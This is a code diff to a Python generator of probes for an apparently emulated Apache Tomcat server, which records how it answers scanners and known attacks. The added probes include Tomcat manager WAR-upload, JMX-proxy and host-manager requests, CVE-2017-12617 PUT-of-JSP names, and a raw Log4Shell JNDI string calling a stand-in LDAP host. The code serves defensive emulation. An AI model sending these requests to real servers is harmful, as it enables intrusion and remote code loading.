@@ -14,6 +14,9 @@ their answers differ or the compiled routes tell them apart (`surface_gaps`): ev
 form (the answer says the connector's `Keep-Alive: timeout=`), every HTTP/1.0 form and every
 form of the portal's session pages (whose cookie is `Secure` over TLS) is captured on both, a
 form being its request line, Connection, Host, further header names and Authorization value.
+`--check` also reads the compiled profiles of profiles/tomcat/ and fails on a route that writes
+one connector's timeout and answers on both ports, a drawn-name route of the missing page that
+takes a real resource, or a PUT name length without a route (`bundle_gaps`).
 The nmap -sV probes need the pinned nmap image
 (Docker) or its cached probe file; without it nmap.yaml is left alone, its section of README.md
 is listed from that file, and `--check` says that it was not checked.
@@ -26,6 +29,7 @@ or drawn at random. Persona values are reached through facts of the target.
 from __future__ import annotations
 
 import base64
+import glob
 import json
 import os
 import re
@@ -61,6 +65,8 @@ RESOURCES = [
     "/portal/contact.html", "/portal/login.jsp", "/portal/css/site.css", "/portal/js/site.js",
     "/portal/img/logo.svg", "/portal/favicon.ico", "/portal/account/orders.jsp", "/portal/api/status",
     "/portal/api/products",
+    "/manager/jmxproxy", "/manager/text", "/manager/status/all", "/manager/html/list",
+    "/host-manager/html/add",
 ]
 
 #: The bytes of the probes that wait for one of the connector's timers (both ports ask them).
@@ -232,9 +238,12 @@ def missing() -> list:
                      ["scanner", "http10"], **R("GET", "/index.html", conn, "HTTP/1.0")))
     for path in SCANNER[:12] + ["/manager/html/list", "/portal/missing.html"]:
         P.append(one(f"scan-head-close-{slug(path)}", f"HEAD {path}", ["scanner"], **R("HEAD", path, "close")))
+    # A route compiled from a drawn name answers every name of that shape, so the shapes without
+    # an extension take a length no real path has: at 8 characters they took /examples/ and
+    # /manager/jmxproxy asked with a query.
     shapes = [
-        ("plain", "/{{rand.alnum:8}}"), ("html", "/{{rand.alnum:8}}.html"), ("jsp", "/{{rand.alnum:8}}.jsp"),
-        ("php", "/{{rand.alnum:8}}.php"), ("slash", "/{{rand.alnum:8}}/"), ("portal", "/portal/{{rand.alnum:8}}"),
+        ("plain", "/{{rand.alnum:13}}"), ("html", "/{{rand.alnum:8}}.html"), ("jsp", "/{{rand.alnum:8}}.jsp"),
+        ("php", "/{{rand.alnum:8}}.php"), ("slash", "/{{rand.alnum:13}}/"), ("portal", "/portal/{{rand.alnum:8}}"),
     ]
     for sname, path in shapes:
         for cname, conn in CONNS:
@@ -242,7 +251,7 @@ def missing() -> list:
                          ["class:notfound"], **R("GET", path, conn)))
         P.append(one(f"rand-head-close-{sname}", f"HEAD a drawn name ({sname})", ["class:notfound"],
                      **R("HEAD", path, "close")))
-    for sname, path in [("manager", "/manager/{{rand.alnum:8}}"), ("docs", "/docs/{{rand.alnum:8}}"),
+    for sname, path in [("manager", "/manager/{{rand.alnum:13}}"), ("docs", "/docs/{{rand.alnum:8}}"),
                         ("examples", "/examples/{{rand.alnum:8}}.jsp"), ("host", "/host-manager/{{rand.alnum:8}}")]:
         for cname, conn in CONNS:
             P.append(one(f"rand-get-{cname}-{sname}", f"GET a drawn name under {sname}, Connection {cname}",
@@ -250,26 +259,49 @@ def missing() -> list:
     return P
 
 
+#: Resources asked with a query for GET and HEAD.
+QUERY_HEAD = ["/", "/index.jsp", "/favicon.ico", "/tomcat.css", "/portal/", "/portal/about.html",
+              "/portal/css/site.css", "/manager/html", "/docs/", "/portal/api/status"]
+
+#: Resources whose answer to a query is not the answer of the bare path: a redirect writes the
+#: query into its Location, and the protected page starts a session. Their queries are not
+#: asked, and the profile answers them with the miss page (README.md of the profile).
+QUERY_OTHER = {"/manager", "/host-manager", "/docs", "/examples", "/portal", "/portal/account/orders.jsp"}
+
+
+#: Resources asked with every method, and with POST also with a query.
+METHOD_TARGETS = ["/", "/portal/", "/manager/html", "/portal/css/site.css", "/portal/login.jsp", "/favicon.ico",
+                  "/docs/", "/portal/api/status", "/RELEASE-NOTES.txt"]
+
+
 def queries() -> list:
-    """Resources asked with a query they have no use for, in two shapes of drawn names."""
+    """Every resource asked with a query it has no use for, in two shapes of drawn names: a
+    path and method answered to both as the bare path is takes any query (the compiler's
+    rule). HEAD is asked in the two connection forms its bare paths are captured with."""
     P = []
-    for path in ["/", "/index.jsp", "/favicon.ico", "/tomcat.css", "/portal/", "/portal/about.html",
-                 "/portal/css/site.css", "/manager/html", "/docs/", "/portal/api/status"]:
+    for path in QUERY_HEAD + [p for p in RESOURCES if p not in QUERY_HEAD and p not in QUERY_OTHER]:
         for shape, q in (("pair", "?{{rand.alnum:3}}={{rand.digits:4}}"), ("word", "?{{rand.hex:8}}")):
             for cname, conn in CONNS:
                 P.append(one(f"query-get-{cname}-{shape}-{slug(path)}",
                              f"GET {path} with a query nobody knows ({shape}), Connection {cname}",
                              tags_of(path, "query"), **R("GET", path + q, conn)))
-        P.append(one(f"query-head-close-{slug(path)}", f"HEAD {path} with a query", tags_of(path, "query"),
-                     **R("HEAD", path + "?{{rand.alnum:3}}={{rand.digits:4}}", "close")))
+        for shape, q in (("pair", "?{{rand.alnum:3}}={{rand.digits:4}}"), ("word", "?{{rand.hex:8}}")):
+            for cname, conn in CONNS[:2]:
+                pid = f"{cname}-{slug(path)}" if shape == "pair" and cname == "close" else f"{cname}-{shape}-{slug(path)}"
+                P.append(one(f"query-head-{pid}", f"HEAD {path} with a query ({shape}), Connection {cname}",
+                             tags_of(path, "query"), **R("HEAD", path + q, conn)))
+    for path in METHOD_TARGETS:
+        for shape, q in (("pair", "?{{rand.alnum:3}}={{rand.digits:4}}"), ("word", "?{{rand.hex:8}}")):
+            for cname, conn in CONNS:
+                P.append(one(f"query-post-{cname}-{shape}-{slug(path)}",
+                             f"POST {path} with a query ({shape}), Connection {cname}", tags_of(path, "query"),
+                             **R("POST", path + q, conn, headers=[FORM], body="name=test&value=1")))
     return P
 
 
 def methods() -> list:
     P = []
-    targets = ["/", "/portal/", "/manager/html", "/portal/css/site.css", "/portal/login.jsp", "/favicon.ico",
-               "/docs/", "/portal/api/status", "/RELEASE-NOTES.txt"]
-    for path in targets:
+    for path in METHOD_TARGETS:
         for method in ("OPTIONS", "PUT", "DELETE", "TRACE", "PATCH"):
             body = "a=1" if method in ("PUT", "PATCH") else ""
             headers = [FORM] if body else []
@@ -425,6 +457,16 @@ def portal() -> list:
     return P
 
 
+#: The class of an attack family where it is not the family's name. The compiler tries the
+#: families of one size in the order of their class names, and a family of the plain port must
+#: come before its TLS twin ("tls-" + name): see `TLS_PREFIX` and `order_gaps`.
+FAMILY_CLASS = {"war-upload": "html-upload", "war-upload-nonce": "html-upload-nonce"}
+
+#: Lengths of the drawn JSP names of the CVE-2017-12617 request beside 5: a route compiled from
+#: a drawn name answers names of exactly that length.
+PUT_NAME_LENGTHS = (1, 2, 3, 4, 6, 7, 8, 9, 10, 11, 12)
+
+
 def attacks() -> list:
     """The requests the best-known Tomcat attacks send, with drawn names: the manager's text
     interface and upload form, the JMX proxy, the host manager, a JSP written with PUT. A family
@@ -441,6 +483,9 @@ def attacks() -> list:
         ("deploy-war", "GET", "/manager/text/deploy?path=/{{rand.alnum:6}}&war=file:/tmp/{{rand.alnum:8}}.war",
          [], ""),
         ("war-upload", "POST", "/manager/html/upload", ["Content-Type: multipart/form-data; boundary=x"], upload),
+        # The form of the HTML interface posts with its CSRF token in the query.
+        ("war-upload-nonce", "POST", "/manager/html/upload?org.apache.catalina.filters.CSRF_NONCE={{rand.hex:32}}",
+         ["Content-Type: multipart/form-data; boundary=x"], upload),
         ("jmxproxy", "GET", "/manager/jmxproxy/?qry={{rand.alnum:6}}:type={{rand.alnum:5}}", [], ""),
         ("host-add", "GET", "/host-manager/text/add?name={{rand.alnum:6}}", [], ""),
     ]
@@ -448,7 +493,7 @@ def attacks() -> list:
         for cname, conn in CONNS:
             for kind, auth in creds:
                 P.append(one(f"{family}-{cname}-{kind}", f"{method} {target}, credentials {kind}, Connection {cname}",
-                             ["attack", f"class:{family}"],
+                             ["attack", f"class:{FAMILY_CLASS.get(family, family)}"],
                              **R(method, target, conn, headers=auth + headers, body=body)))
     for name, method, target in [
         ("put-jsp-slash", "PUT", "/{{rand.alnum:5}}.jsp/"), ("put-jsp", "PUT", "/{{rand.alnum:5}}.jsp"),
@@ -457,6 +502,11 @@ def attacks() -> list:
         for cname, conn in CONNS:
             P.append(one(f"drawn-{name}-{cname}", f"{method} {target}, Connection {cname}", ["attack"],
                          **R(method, target, conn, body="x" if method == "PUT" else "")))
+    for n in PUT_NAME_LENGTHS:
+        target = f"/{{{{rand.alnum:{n}}}}}.jsp/"
+        for cname, conn in CONNS:
+            P.append(one(f"drawn-put-jsp-slash-{n}-{cname}", f"PUT {target}, Connection {cname}", ["attack"],
+                         **R("PUT", target, conn, body="x")))
     return P
 
 
@@ -480,13 +530,13 @@ def timers() -> list:
 #: or no compiled route asks for them.
 PLAIN_HEADERS = {"host", "connection", "content-length", "user-agent", "accept"}
 
-#: The limit probes whose answer the TLS connector gives differently (400 where the plain port
-#: says 414, another page), asked there as well.
 #: The HTTP/1.0 requests of nmap -sV (the payloads of nmap.yaml) that no other probe sends over
 #: TLS: a version scan of the TLS port sends them inside TLS.
 NMAP_REQUESTS = [("options", "OPTIONS / HTTP/1.0\r\n\r\n"),
                  ("fourohfour", "GET /nice%20ports%2C/Tri%6Eity.txt%2ebak HTTP/1.0\r\n\r\n")]
 
+#: The limit probes whose answer the TLS connector gives differently (400 where the plain port
+#: says 414, another page), asked there as well.
 TLS_LIMITS = {"uri-7900", "uri-8300", "header-7900", "header-8300", "header-lines-100", "header-lines-101",
               "uri-long", "header-long"}
 
@@ -576,6 +626,75 @@ def surface_gaps(files: dict) -> list:
     return out
 
 
+def order_gaps(files: dict) -> list:
+    """What the naming of the TLS probes and of the classes must keep (see TLS_PREFIX)."""
+    probes = [(p, p.get("transport", spec[1].get("transport", "tcp")), p.get("service", spec[1].get("service")))
+              for spec in files.values() for p in spec[2]]
+    plain, over = {}, {}
+    for p, transport, service in probes:
+        sends = tuple(v for k, v in p["steps"] if k == "send")
+        if sends and (service == "http" or transport == "tls"):
+            (over if transport == "tls" else plain).setdefault(sends, []).append(p["id"])
+    out = [f"tomcat/{min(ids)} sends what tomcat/{min(plain[sends])} sends and sorts after it"
+           for sends, ids in over.items() if sends in plain and not min(ids) < min(plain[sends])]
+    classes = {t[len("class:"):] for p, _, _ in probes for t in p["tags"] if t.startswith("class:")}
+    for name in sorted(classes):
+        if not name.startswith("tls-") and f"tls-{name}" in classes and not name < f"tls-{name}":
+            out.append(f"class {name} is tried after its TLS twin")
+    return out
+
+
+#: The connectors' `Keep-Alive: timeout=` (seconds) by whether the request came over TLS.
+CONNECTOR_TIMEOUT = {False: "20", True: "60"}
+
+
+def bundle_gaps(bundle: str) -> list:
+    """What a compiled profile of these sets gets wrong that can be read from its routes: a
+    generalised rule that writes one connector's timeout and is open to the other port, a
+    drawn-name route of a missing page that takes a real resource, a PUT name length without a
+    route."""
+    import yaml
+
+    routes = []
+    loader = getattr(yaml, "CSafeLoader", yaml.SafeLoader)
+    for path in sorted(glob.glob(os.path.join(bundle, "routes", "*.yaml"))):
+        with open(path, encoding="utf-8") as f:
+            doc = yaml.load(f, Loader=loader)
+        routes += doc["routes"] if isinstance(doc, dict) else doc
+    out = []
+    drawn_404, put_lengths = [], set()
+    for r in routes:
+        rid, match, response = r["id"], r.get("match", {}), r.get("response", {})
+        when = (r.get("when") or {}).get("all", [r.get("when") or {}])
+        headers = json.dumps(response.get("headers", []))
+        if "class" in match:
+            tls = next((c["tls"] for c in when if "tls" in c), None)
+            for timeout in set(re.findall(r"Keep-Alive: timeout=([0-9]+)", headers)):
+                if tls is None or CONNECTOR_TIMEOUT[tls] != timeout:
+                    other = {None: "both ports", True: "the TLS port", False: "the plain port"}[tls]
+                    out.append(f"{rid} writes timeout={timeout} and answers on {other}")
+        parametric = match.get("parametric")
+        if not parametric:
+            continue
+        params = {c["field"]["name"]: c["field"]["value"].get("regex", "") for c in when
+                  if c.get("field", {}).get("from") == "param"}
+        length = re.fullmatch(r"\^\[A-Za-z0-9\]\{([0-9]+)\}\$", next(iter(params.values()), ""))
+        if len(params) != 1 or not length:
+            continue
+        name, n = next(iter(params)), int(length.group(1))
+        pattern = parametric["path"]
+        if parametric.get("method", {}).get("equals") == "PUT" and pattern == "/{" + name + "}.jsp/":
+            put_lengths.add(n)
+        if " 404" in response.get("status", "") and parametric.get("method", {}).get("equals") == "GET":
+            before, _, after = pattern.partition("{" + name + "}")
+            drawn_404.append((rid, re.compile(re.escape(before) + f"[A-Za-z0-9]{{{n}}}" + re.escape(after))))
+    for rid, pattern in drawn_404:
+        out += [f"{rid} answers {path} with the missing page" for path in RESOURCES if pattern.fullmatch(path)]
+    out += [f"no route for PUT of a JSP name of {n} characters" for n in (5, *PUT_NAME_LENGTHS)
+            if n not in put_lengths]
+    return sorted(set(out))
+
+
 def conditional() -> list:
     """Requests built from the validators the server sent (format 2), and fixed dates."""
     ETAG = r'(?mi)^ETag:[ \t]*((?:W/)?"[^"\r\n]*")'
@@ -623,6 +742,29 @@ def conditional() -> list:
 
 def raw(pid, desc, tags, payload, wait=RC):
     return probe(pid, desc, tags, send(payload), recv(wait))
+
+
+#: The bytes Tomcat refuses anywhere in a request-target and that a scanner sends raw. The
+#: compiler has no rule for them in a query (profile README.md): these probes are the captured
+#: evidence for one.
+REFUSED_QUERY = [("quote", '"'), ("lt", "<"), ("gt", ">"), ("bracket-open", "["), ("bracket-close", "]"),
+                 ("brace-open", "{"), ("brace-close", "}"), ("pipe", "|"), ("caret", "^"), ("backtick", "`"),
+                 ("backslash", "\\"), ("hash", "#")]
+
+#: A Log4Shell request as scanners send it, raw, on the pages they try. The page of the refusal
+#: writes the target, so the name in it is fixed: a drawn part of a value cannot be compiled.
+JNDI = "?x=${jndi:ldap://callback.invalid/a}"
+
+
+def refused_queries() -> list:
+    """Raw bytes in a query that the server refuses with 400."""
+    h = "Host: {{target.host}}\r\n"
+    P = [raw(f"query-refused-{name}", f"A raw {ch} in the query", ["malformed", "query"],
+             f"GET /?a={ch}b HTTP/1.1\r\n{h}Connection: close\r\n\r\n") for name, ch in REFUSED_QUERY]
+    P += [raw(f"query-jndi-{slug(path)}", f"A raw JNDI lookup in a query of {path}", ["malformed", "query"],
+              f"GET {path}{JNDI} HTTP/1.1\r\n{h}Connection: close\r\n\r\n")
+          for path in ["/", "/portal/", "/manager/html"]]
+    return P
 
 
 def malformed() -> list:
@@ -701,7 +843,7 @@ def malformed() -> list:
         raw("null-bytes", "Only NUL bytes", bad, "\x00" * 16),
         raw("cr-only", "A CR in the request line", bad, f"GET /\rindex HTTP/1.1\r\n{h}Connection: close\r\n\r\n"),
     ]
-    return P
+    return P + refused_queries()
 
 
 def tls_port() -> list:
@@ -797,6 +939,20 @@ NMAP_NAMES = ("GetRequest", "HTTPOptions", "RTSPRequest", "FourOhFourRequest", "
               "SSLSessionReq", "TLSSessionReq", "SIPOptions", "LPDString", "SMBProgNeg", "TerminalServerCookie")
 
 
+#: The prefix of a TLS probe's id. It sorts before every plain id: where both ports get the
+#: very same request and answer it differently (the connector's `Keep-Alive: timeout=`), the
+#: compiler puts the condition "over TLS" on the route whose id sorts first and leaves the plain
+#: one as the default. Only then are the rules of both ports' families tried and told apart.
+TLS_PREFIX = "a-tls-"
+
+
+def flows() -> list:
+    """The probes of browsers() and conditional() that send more than one request: a route they
+    share with a family must exist on both ports, or the other port's default answers for it."""
+    return [dict(p, tags=list(p["tags"])) for p in browsers() + conditional()
+            if sum(k == "send" for k, _ in p["steps"]) > 1]
+
+
 def over_tls() -> list:
     """What the HTTP files ask, over TLS: the answers to sessions, logins and redirects differ."""
     P = []
@@ -839,11 +995,15 @@ def over_tls() -> list:
     P += [raw(f"nmap-request-{name}", f"nmap -sV {name} request inside TLS", ["scanner"], data)
           for name, data in NMAP_REQUESTS]
     P += timers()
+    have = {p["id"] for p in P}
+    P += [p for p in flows() if p["id"] not in have]
+    P += [p for p in refused_queries() if p["id"] in ("query-refused-bracket-open", "query-jndi-root",
+                                                      "query-jndi-portal-slash")]
     # Ids are unique in a set, and a timing class holds one transport.
     for p in P:
         for k in ("transport", "service"):
             p.pop(k, None)
-        p["id"] = "tls-" + p["id"]
+        p["id"] = TLS_PREFIX + p["id"]
         p["tags"] = ["class:tls-" + t[len("class:"):] if t.startswith("class:") else t for t in p["tags"]]
     return P
 
@@ -1091,6 +1251,10 @@ def main(argv: list) -> int:
     if gaps:
         print("the two ports are not asked alike:\n  " + "\n  ".join(gaps), file=sys.stderr)
         return 2
+    gaps = order_gaps(all_sets["tomcat"])
+    if gaps:
+        print("the TLS probes would be compiled wrongly:\n  " + "\n  ".join(gaps), file=sys.stderr)
+        return 2
     changed = []
     for set_name, files in all_sets.items():
         ids = [p["id"] for s in files.values() for p in s[2]]
@@ -1118,7 +1282,20 @@ def main(argv: list) -> int:
     for name in unchecked:
         print(f"{name}: not checked" if check else f"{name}: left as it is")
     print(f"{len(changed)} files " + ("would change" if check else "written"))
-    return 1 if check and changed else 0
+    wrong = []
+    if check:
+        root = os.path.dirname(os.path.dirname(gen.CORPUS))
+        for bundle in sorted(glob.glob(os.path.join(root, "profiles", "tomcat", "*", "bundle"))):
+            try:
+                gaps = bundle_gaps(bundle)
+            except ImportError:
+                print(f"SKIPPED the check of {os.path.relpath(bundle, root)}: PyYAML is not installed")
+                continue
+            wrong += gaps
+            print(f"{os.path.relpath(bundle, root)}: {len(gaps)} defects")
+        if wrong:
+            print("the compiled profile answers wrongly:\n  " + "\n  ".join(wrong), file=sys.stderr)
+    return 1 if check and (changed or wrong) else 0
 
 
 if __name__ == "__main__":
